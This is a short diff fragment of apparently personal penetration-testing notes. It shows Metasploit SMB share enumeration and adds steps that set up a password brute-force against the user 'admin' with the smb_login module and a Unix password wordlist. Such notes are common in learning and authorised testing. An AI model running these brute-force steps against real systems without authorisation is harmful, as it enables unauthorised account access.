@@ -22,3 +22,8 @@ msf>set ShowFiles true
 msf>run
 Terminal Output: - public - (DS), - john - (DS).....
 //We can access these shares (Disks Shares) if we get legitimate credentials
+//Now we try to use brute force with user "admin", that we got in the previous enumaration phase.
+msf>search smb_login
+msf>use 1
+msf>set SMBUser admin
+msf>set PASS_FILE /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
